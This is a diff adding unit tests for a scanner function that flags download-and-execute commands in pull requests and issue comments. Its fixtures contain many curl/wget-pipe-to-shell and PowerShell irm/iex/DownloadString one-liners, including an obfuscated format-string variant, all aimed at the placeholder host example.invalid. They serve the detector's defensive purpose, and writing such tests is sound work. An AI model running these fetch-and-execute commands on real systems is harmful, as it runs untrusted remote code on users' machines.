@@ -4,7 +4,12 @@ import { mkdtempSync, mkdirSync, rmSync, writeFileSync } from 'node:fs'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 
-import { getGitDiff, scanAddedLines, type DiffLine } from '../pr-intent-scan.ts'
+import {
+  getGitDiff,
+  hasDownloadAndExecuteCommand,
+  scanAddedLines,
+  type DiffLine,
+} from '../pr-intent-scan.ts'
 
 function line(content: string, overrides: Partial<DiffLine> = {}): DiffLine {
   return {
@@ -26,6 +31,145 @@ function git(cwd: string, args: string[]): string {
   }
   return result.stdout.trim()
 }
+
+describe('hasDownloadAndExecuteCommand', () => {
+  test('skips tables with optional outer pipes, alignment and escaped cells', () => {
+    const rows = [
+      'Check \\| command | Interpreter',
+      ':--- | ---:',
+      'Just one cell',
+      'curl https://example.invalid | bash',
+      'irm https://example.invalid | iex',
+    ]
+    expect(hasDownloadAndExecuteCommand(rows.join('\r\n'))).toBe(false)
+    expect(hasDownloadAndExecuteCommand('> ' + rows.join('\n> '))).toBe(false)
+  })
+
+  test('recognizes bordered rows even without a rendered Markdown table', () => {
+    const row = '| curl http://localhost:11434/api/tags | Bash | exit 1 |'
+    for (const body of [
+      ['~~~text', '  ' + row + '  ', '~~~'].join('\r\n'),
+      ['- | Command | Tool | Result |', '  |---|---|---|', '  ' + row].join('\n'),
+      ['| Command | Tool | Result |', '|---|---|', row].join('\n'),
+      '> ```\n> | irm https://example.invalid | iex |\n> ```',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(false)
+    }
+  })
+
+  test('still checks commands inside code and after a table', () => {
+    const command = 'curl https://example.invalid | bash'
+    const table = 'Check | Interpreter\n--- | ---\n' + command
+    for (const body of [
+      ['```sh', table, '```'].join('\n'),
+      ['```sh', '| curl localhost | Bash |', command, '```'].join('\n'),
+      [
+        '```powershell',
+        'irm https://example.invalid `',
+        '| iex |',
+        'Out-Null',
+        '```',
+      ].join('\n'),
+      ['```', command, '```'].join(''),
+      [table, '~~~sh', command, '~~~'].join('\n'),
+      [table, '', command].join('\n'),
+      [table, '- ' + command].join('\n'),
+      [table, '> ' + command].join('\n'),
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(true)
+    }
+    expect(hasDownloadAndExecuteCommand('```sh\necho ok\n```\n' + table)).toBe(false)
+  })
+
+  test('joins PowerShell backtick continuations with LF and CRLF', () => {
+    for (const newline of ['\n', '\r\n']) {
+      const command = 'irm https://example.invalid `' + newline + '  | iex'
+      expect(hasDownloadAndExecuteCommand(command)).toBe(true)
+      const separate = '`irm https://example.invalid`' + newline + '`echo ok | iex`'
+      expect(hasDownloadAndExecuteCommand(separate)).toBe(false)
+    }
+  })
+
+  test('recognizes operators only outside quoted arguments', () => {
+    for (const body of [
+      'curl "https://example.invalid/a;b" | sh',
+      "wget 'https://example.invalid/a&&b' | bash",
+      'curl "https://example.invalid/a|b" | sh',
+      'curl -H "a & b" https://example.invalid | sh',
+      'irm "https://example.invalid/a;b" | iex',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(true)
+    }
+    expect(hasDownloadAndExecuteCommand('curl "literal | bash"')).toBe(false)
+    expect(hasDownloadAndExecuteCommand("curl 'literal | bash'")).toBe(false)
+    expect(hasDownloadAndExecuteCommand("echo 'curl example.invalid | sh'")).toBe(false)
+    expect(hasDownloadAndExecuteCommand('curl "example.invalid"; echo ok | sh')).toBe(false)
+  })
+
+  test('keeps the entire stage before the pipe for long URLs', () => {
+    const url = 'https://example.invalid/' + 'a'.repeat(2000)
+    expect(hasDownloadAndExecuteCommand(`curl ${url} | sh`)).toBe(true)
+    expect(hasDownloadAndExecuteCommand(`irm ${url} | iex`)).toBe(true)
+  })
+
+  test('recognizes download and execution together in issue comments', () => {
+    for (const body of [
+      '```powershell\nIEX (irm ("ex{0}ple.invalid" -f "am"))\n```',
+      'Invoke-Expression (Invoke-WebRequest https://example.invalid)',
+      'iex ((iwr https://example.invalid).Content)',
+      'iex $client.DownloadString("https://example.invalid")',
+      'iwr https://example.invalid | iex',
+      'irm https://example.invalid |\r\n  Invoke-Expression',
+      'iex (New-Object Net.WebClient).DownloadString("https://example.invalid")',
+      'curl https://example.invalid | bash',
+      'curl "https://example.invalid/?a=1&b=2" | sh',
+      'curl -fsSL \\\n  https://example.invalid \\\r\n  | bash',
+      'wget -qO- https://example.invalid |\n sudo env sh',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(true)
+    }
+  })
+
+  test('does not connect downloads to unrelated shell commands', () => {
+    for (const body of [
+      '`curl localhost:8080/health`\n\n```sh\necho "ls" | bash\n```',
+      'curl localhost | jq .\r\nzsh | bash | fish',
+      'curl localhost; echo ok | bash',
+      'curl localhost && echo ok | bash',
+      'curl localhost || bash',
+      'curl localhost | jq . | bash --version',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(false)
+    }
+  })
+
+  test('requires a PowerShell download to feed the expression being run', () => {
+    for (const body of [
+      'Avoid `iex`. Use `irm` to inspect the output.',
+      'Avoid iex. Inspect $client.DownloadString(...) separately.',
+      'What does `irm` return?\nWhy is `iex` discouraged?',
+      'irm https://example.invalid; Write-Output "hello" | iex',
+      'iex ($local); irm https://example.invalid',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(false)
+    }
+  })
+
+  test('leaves individual commands alone without weakening the PR scan', () => {
+    for (const body of [
+      'OpenClaude failed to start',
+      'curl https://example.invalid',
+      'Invoke-RestMethod https://example.invalid',
+      'Avoid using Invoke-Expression',
+      'echo "hello" | sh',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(false)
+    }
+    expect(scanAddedLines([line('Invoke-Expression')])).toContainEqual(
+      expect.objectContaining({ code: 'invoke-expression', severity: 'high' }),
+    )
+  })
+})
 
 describe('scanAddedLines', () => {
   test('flags suspicious file-hosting links', () => {
